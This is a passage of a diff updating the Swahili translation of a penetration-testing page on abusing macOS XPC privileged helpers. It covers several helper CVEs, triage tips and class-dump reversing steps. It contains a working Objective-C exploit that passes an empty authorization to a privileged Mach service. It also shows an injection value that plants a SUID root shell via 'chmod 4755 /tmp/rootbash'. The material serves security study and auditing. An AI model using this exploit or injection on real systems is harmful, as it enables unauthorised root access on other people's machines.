+tengeneza kwa urahisi shell ya SUID root. Maelezo katika [maandishi haya](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/).<sup>[[6]](#references)</sup>
+- **CVE-2025-55076 – Plugin Alliance InstallationHelper**: Kisikilizaji hurudisha YES kila wakati na muundo uleule wa NULL `AuthorizationCopyRights` unaonekana katika `checkAuthorization:`. Mbinu ya `exchangeAppWithReply:` inaunganisha ingizo la mshambulizi kwenye mfuatano wa `system()` mara mbili, kwa hiyo kuingiza herufi maalum za shell katika `appPath` (kwa mfano `"/Applications/Test.app";chmod 4755 /tmp/rootbash;`) husababisha utekelezaji wa msimbo kama root kupitia huduma ya Mach `com.plugin-alliance.pa-installationhelper`. Maelezo zaidi [hapa](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/).<sup>[[7]](#references)</sup>
+- **CVE-2024-4395 – Jamf Compliance Editor helper**: Kuendesha ukaguzi huunda `/Library/LaunchDaemons/com.jamf.complianceeditor.helper.plist`, hufichua huduma ya Mach `com.jamf.complianceeditor.helper`, na hutoa `-executeScriptAt:arguments:then:` bila kuthibitisha `AuthorizationExternalForm` ya mpigaji au sahihi ya msimbo. Unyonyaji rahisi huunda marejeleo tupu kwa `AuthorizationCreate`, huunganisha kwa kutumia `[[NSXPCConnection alloc] initWithMachServiceName:options:NSXPCConnectionPrivileged]`, na kuita mbinu hiyo ili kutekeleza faili-bainari zozote kama root. Maelezo kamili ya uchanganuzi wa ndani (pamoja na PoC) katika [maandishi ya Mykola Grymalyuk](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html).<sup>[[4]](#references)</sup>
+- **CVE-2025-25251 – FortiClient Mac helper**: FortiClient Mac 7.0.0–7.0.14, 7.2.0–7.2.8 na 7.4.0–7.4.2 zilikubali ujumbe wa XPC ulioundwa mahususi na kufikishwa kwa helper yenye mapendeleo ambayo haikuwa na vizuizi vya uidhinishaji. Kwa kuwa helper iliitegemea `AuthorizationRef` yake yenyewe yenye mapendeleo, mtumiaji yeyote wa ndani aliyeweza kutuma ujumbe kwa huduma angeweza kuilazimisha kutekeleza mabadiliko ya usanidi au amri zozote kama root. Maelezo katika [muhtasari wa ushauri wa SentinelOne](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/).<sup>[[5]](#references)</sup>
 
-- App inapokuwa na GUI na helper, linganisha code requirements zao na uangalie ikiwa `shouldAcceptNewConnection` inafunga listener kwa `-setCodeSigningRequirement:` (au inathibitisha `SecCodeCopySigningInformation`). Kukosekana kwa checks mara nyingi husababisha scenarios za CWE-863 kama kwenye kesi ya Jamf. Ukaguzi wa haraka huonekana hivi:
+#### <span class="translation-source-anchor" id="rapid-triage-tips"></span>Vidokezo vya uchunguzi wa haraka
+
+- Programu inapokuwa na kiolesura cha GUI na helper, linganisha mahitaji ya msimbo ya kila moja na uangalie kama `shouldAcceptNewConnection` hufunga kisikilizaji kwa `-setCodeSigningRequirement:` (au huthibitisha `SecCodeCopySigningInformation`). Ukosefu wa ukaguzi kwa kawaida husababisha hali za CWE-863 kama ilivyokuwa kwa Jamf. Huu hapa mfano wa haraka:
+
 ```bash
 codesign --display --requirements - /Applications/Jamf\ Compliance\ Editor.app
 ```
-- Linganisha kile ambacho helper *inafikiri* inaruhusu na kile ambacho client inatoa. Wakati wa reversing, weka breakpoint kwenye `AuthorizationCopyRights` na uthibitishe kuwa `AuthorizationRef` inatoka kwenye `AuthorizationCreateFromExternalForm` (iliyotolewa na client), badala ya context yenye privileged ya helper yenyewe; vinginevyo huenda umebaini pattern ya CWE-863 inayofanana na kesi zilizo hapo juu.
 
-## Kuchunguza Authorization
+- Linganisha kile helper *inachodhani* kinaidhinisha na kile mteja anachotoa. Unapochanganua, weka breki kwenye `AuthorizationCopyRights` na uthibitishe kuwa `AuthorizationRef` imetoka kwa `AuthorizationCreateFromExternalForm` (iliyotolewa na mteja) badala ya muktadha wa helper yenyewe wenye mapendeleo; la sivyo, huenda umepata muundo wa CWE-863 unaofanana na mifano iliyo hapo juu.
 
-### Kukagua kama EvenBetterAuthorization inatumika
+## <span class="translation-source-anchor" id="reversing-authorization"></span>Uchanganuzi wa Uidhinishaji
 
-Ukikuta function: **`[HelperTool checkAuthorization:command:]`**, kuna uwezekano process inatumia schema iliyotajwa awali ya authorization:
+### <span class="translation-source-anchor" id="checking-if-evenbetterauthorization-is-used"></span>Kukagua kama EvenBetterAuthorization inatumika
+
+Ukipata chaguo hili la kukokotoa: **`[HelperTool checkAuthorization:command:]`** , huenda mchakato unatumia mpangilio wa uidhinishaji uliotajwa awali:
 
 <figure><img src="../../../../../images/image (42).png" alt=""><figcaption></figcaption></figure>
 
-Ikiwa function hii inaita APIs kama `AuthorizationCreateFromExternalForm`, `authorizationRightForCommand`, `AuthorizationCopyRights`, na `AuthorizationFree`, inatumia pattern ya [**EvenBetterAuthorizationSample**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L101-L154).
+Ikiwa chaguo hili la kukokotoa linaita API kama vile `AuthorizationCreateFromExternalForm`, `authorizationRightForCommand`, `AuthorizationCopyRights`, na `AuthorizationFree`, linatumia muundo wa [**EvenBetterAuthorizationSample**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L101-L154).
 
-Kagua **`/var/db/auth.db`** ili kuona kama inawezekana kupata permissions za kuita privileged action fulani bila user interaction.
+Kagua **`/var/db/auth.db`** kuona kama inawezekana kupata ruhusa za kuita kitendo fulani chenye mapendeleo bila mwingiliano wa mtumiaji.
 
-### Mawasiliano ya Protocol
+### <span class="translation-source-anchor" id="protocol-communication"></span>Mawasiliano ya Itifaki
 
-Kisha, unahitaji kupata protocol schema ili uweze kuanzisha mawasiliano na XPC service.
+Kisha, unahitaji kupata muundo wa itifaki ili uweze kuanzisha mawasiliano na huduma ya XPC.
 
-Function **`shouldAcceptNewConnection`** inaonyesha protocol inayotolewa:
+Kitendakazi **`shouldAcceptNewConnection`** huonyesha itifaki inayotolewa:
 
 <figure><img src="../../../../../images/image (44).png" alt=""><figcaption></figcaption></figure>
 
-Katika hali hii, tuna kitu sawa na kilicho kwenye EvenBetterAuthorizationSample, [**angalia mstari huu**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L94).
+Katika hali hii, tunacho kilekile kama katika EvenBetterAuthorizationSample, [**angalia mstari huu**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L94).
 
-Baada ya kujua jina la protocol inayotumika, inawezekana **kudump header definition yake** kwa:
+Kwa kujua jina la itifaki inayotumika, inawezekana **kutupa ufafanuzi wa kichwa chake** kwa kutumia:
+
 ```bash
 class-dump /Library/PrivilegedHelperTools/com.example.HelperTool
 
@@ -325,33 +346,37 @@ class-dump /Library/PrivilegedHelperTools/com.example.HelperTool
 @end
 [...]
 ```
-Mwishowe, tunahitaji tu kujua **name of the exposed Mach Service** ili kuanzisha mawasiliano nayo. Kuna njia kadhaa za kuipata:
 
-- Katika **`[HelperTool init]`**, ambapo unaweza kuona Mach Service inayotumika:
+Mwishowe, tunahitaji tu kujua **jina la Huduma ya Mach iliyowekwa wazi** ili kuanzisha mawasiliano nayo. Kuna njia kadhaa za kupata hili:
+
+- Katika **`[HelperTool init]`** ambapo unaweza kuona Huduma ya Mach inayotumika:
 
 <figure><img src="../../../../../images/image (41).png" alt=""><figcaption></figcaption></figure>
 
-- Katika launchd plist:
+- Katika faili ya plist ya launchd:
+
 ```xml
 cat /Library/LaunchDaemons/com.example.HelperTool.plist
 
 [...]
 
-<key>MachServices</key>
-<dict>
-<key>com.example.HelperTool</key>
-<true/>
-</dict>
+	<key>MachServices</key>
+	<dict>
+		<key>com.example.HelperTool</key>
+		<true/>
+	</dict>
 [...]
 ```
-### Mfano wa Exploit
 
-Katika mfano huu vimeundwa:
+### <span class="translation-source-anchor" id="exploit-example"></span>Mfano wa Unyonyaji
 
-- Ufafanuzi wa protocol yenye functions
-- Auth tupu ya kutumia kuomba access
-- Muunganisho kwenye XPC service
-- Wito wa function ikiwa muunganisho ulifanikiwa
+Katika mfano huu vinaundwa:
+
+- Ufafanuzi wa itifaki yenye vitendakazi
+- Uidhinishaji tupu wa kutumia kuomba ufikiaji
+- Muunganisho kwenye huduma ya XPC
+- Wito wa kitendakazi ikiwa muunganisho ulifanikiwa
+
 ```objectivec
 // gcc -framework Foundation -framework Security expl.m -o expl
 
@@ -371,79 +396,80 @@ static NSString* XPCServiceName = @"com.example.XPCHelper";
 @end
 
 int main(void) {
-NSData *authData;
-OSStatus status;
-AuthorizationExternalForm authForm;
-AuthorizationRef authReference = {0};
-NSString *proxyAddress = @"127.0.0.1";
-NSString *proxyPort = @"4444";
-Boolean isProxyEnabled = true;
+    NSData *authData;
+    OSStatus status;
+    AuthorizationExternalForm authForm;
+    AuthorizationRef authReference = {0};
+    NSString *proxyAddress = @"127.0.0.1";
+    NSString *proxyPort = @"4444";
+    Boolean isProxyEnabled = true;
 
-// Create an empty authorization reference
-status = AuthorizationCreate(NULL, kAuthorizationEmptyEnvironment, kAuthorizationFlagDefaults, &authReference);
-const char* errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
-NSLog(@"OSStatus: %s", errorMsg);
+    // Create an empty authorization reference
+    status = AuthorizationCreate(NULL, kAuthorizationEmptyEnvironment, kAuthorizationFlagDefaults, &authReference);
+    const char* errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
+    NSLog(@"OSStatus: %s", errorMsg);
 
-// Convert the authorization reference to an external form
-if (status == errAuthorizationSuccess) {
-status = AuthorizationMakeExternalForm(authReference, &authForm);
-errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
-NSLog(@"OSStatus: %s", errorMsg);
-}
+    // Convert the authorization reference to an external form
+    if (status == errAuthorizationSuccess) {
+        status = AuthorizationMakeExternalForm(authReference, &authForm);
+        errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
+        NSLog(@"OSStatus: %s", errorMsg);
+    }
 
-// Convert the external form to NSData for transmission
-if (status == errAuthorizationSuccess) {
-authData = [[NSData alloc] initWithBytes:&authForm length:sizeof(authForm)];
-errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
-NSLog(@"OSStatus: %s", errorMsg);
-}
+    // Convert the external form to NSData for transmission
+    if (status == errAuthorizationSuccess) {
+        authData = [[NSData alloc] initWithBytes:&authForm length:sizeof(authForm)];
+        errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
+        NSLog(@"OSStatus: %s", errorMsg);
+    }
 
-// Ensure the authorization was successful
-assert(status == errAuthorizationSuccess);
+    // Ensure the authorization was successful
+    assert(status == errAuthorizationSuccess);
 
-// Establish an XPC connection
-NSString *serviceName = XPCServiceName;
-NSXPCConnection *xpcConnection = [[NSXPCConnection alloc] initWithMachServiceName:serviceName options:0x1000];
-NSXPCInterface *xpcInterface = [NSXPCInterface interfaceWithProtocol:@protocol(XPCHelperProtocol)];
-[xpcConnection setRemoteObjectInterface:xpcInterface];
-[xpcConnection resume];
+    // Establish an XPC connection
+    NSString *serviceName = XPCServiceName;
+    NSXPCConnection *xpcConnection = [[NSXPCConnection alloc] initWithMachServiceName:serviceName options:0x1000];
+    NSXPCInterface *xpcInterface = [NSXPCInterface interfaceWithProtocol:@protocol(XPCHelperProtocol)];
+    [xpcConnection setRemoteObjectInterface:xpcInterface];
+    [xpcConnection resume];
 
-// Handle errors for the XPC connection
-id remoteProxy = [xpcConnection remoteObjectProxyWithErrorHandler:^(NSError *error) {
-NSLog(@"[-] Connection error");
-NSLog(@"[-] Error: %@", error);
-}];
+    // Handle errors for the XPC connection
+    id remoteProxy = [xpcConnection remoteObjectProxyWithErrorHandler:^(NSError *error) {
+        NSLog(@"[-] Connection error");
+        NSLog(@"[-] Error: %@", error);
+    }];
 
-// Log the remote proxy and connection objects
-NSLog(@"Remote Proxy: %@", remoteProxy);
-NSLog(@"XPC Connection: %@", xpcConnection);
+    // Log the remote proxy and connection objects
+    NSLog(@"Remote Proxy: %@", remoteProxy);
+    NSLog(@"XPC Connection: %@", xpcConnection);
 
-// Use the legacy method to configure the proxy
-[remoteProxy legacyConfigureProxyWithAuthorization:authData enabled:isProxyEnabled host:proxyAddress port:proxyPort reply:^(NSError *error, BOOL success) {
-NSLog(@"Response: %@", error);
-}];
+    // Use the legacy method to configure the proxy
+    [remoteProxy legacyConfigureProxyWithAuthorization:authData enabled:isProxyEnabled host:proxyAddress port:proxyPort reply:^(NSError *error, BOOL success) {
+        NSLog(@"Response: %@", error);
+    }];
 
-// Allow some time for the operation to complete
-[NSThread sleepForTimeInterval:10.0f];
+    // Allow some time for the operation to complete
+    [NSThread sleepForTimeInterval:10.0f];
 
-NSLog(@"Finished!");
+    NSLog(@"Finished!");
 }
 ```
-## Wasaidizi wengine wa XPC wa privilege waliotumiwa vibaya
+
+## <span class="translation-source-anchor" id="other-xpc-privilege-helpers-abused"></span>Visaidizi vingine vya upendeleo vya XPC vilivyotumiwa vibaya
 
 - [https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)<sup>[[8]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [Apple Developer — EvenBetterAuthorizationSample](https://developer.apple.com/library/archive/samplecode/EvenBetterAuthorizationSample/Introduction/Intro.html) ([mirror on GitHub](https://github.com/brenwell/EvenBetterAuthorizationSample))
-- [2] [Apple Developer — Huduma za Authorization](https://developer.apple.com/documentation/security/authorization-services)
+- [1] [Apple Developer — EvenBetterAuthorizationSample](https://developer.apple.com/library/archive/samplecode/EvenBetterAuthorizationSample/Introduction/Intro.html) ([nakala kwenye GitHub](https://github.com/brenwell/EvenBetterAuthorizationSample))
+- [2] [Apple Developer — Huduma za Uidhinishaji](https://developer.apple.com/documentation/security/authorization-services)
 - [3] [Apple Developer — `AuthorizationCopyRights`](https://developer.apple.com/documentation/security/authorizationcopyrights(_:_:_:_:_:))
-- [4] [CVE-2024-4395: Kuongezeka kwa Privilege katika Jamf Compliance Editor](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html)
-- [5] [CVE-2025-25251: Dosari ya Kuongezeka kwa Privilege katika FortiClient Mac](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/)
-- [6] [CVE-2025-65842 – Kuongezeka kwa Privilege ya Ndani katika Huduma ya Acustica Audio HelperTool XPC kwenye Aquarius Desktop kwenye macOS](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/)
-- [7] [CVE-2025-55076 – Kuongezeka kwa Privilege ya Ndani katika Huduma ya Plugin Alliance InstallationHelper XPC](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/)
-- [8] [CVE-2019-8805: Kuongezeka kwa Privilege katika Apple EndpointSecurity framework (SecureLayer7)](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)
-- [9] [Apple Open Source — AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h)
-- [10] [Marejeo ya Haki za Authorization (dssw.co.uk)](https://www.dssw.co.uk/reference/authorization-rights/)
+- [4] [CVE-2024-4395: Kupandisha Haki za Mtumiaji katika Jamf Compliance Editor](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html)
+- [5] [CVE-2025-25251: Hitilafu ya Kupandisha Haki za Mtumiaji katika FortiClient Mac](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/)
+- [6] [CVE-2025-65842 – Kupandisha Haki za Mtumiaji kwa Njia ya Karibu kupitia Huduma ya XPC ya Acustica Audio HelperTool katika Aquarius Desktop kwenye macOS](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/)
+- [7] [CVE-2025-55076 – Kupandisha Haki za Mtumiaji kwa Njia ya Karibu kupitia Huduma ya XPC ya Plugin Alliance InstallationHelper](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/)
+- [8] [CVE-2019-8805: Kupandisha Haki za Mtumiaji katika mfumo wa Apple EndpointSecurity (SecureLayer7)](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)
+- [9] [Chanzo Huria cha Apple — AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h)
+- [10] [Rejeleo la Haki za Uidhinishaji (dssw.co.uk)](https://www.dssw.co.uk/reference/authorization-rights/)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
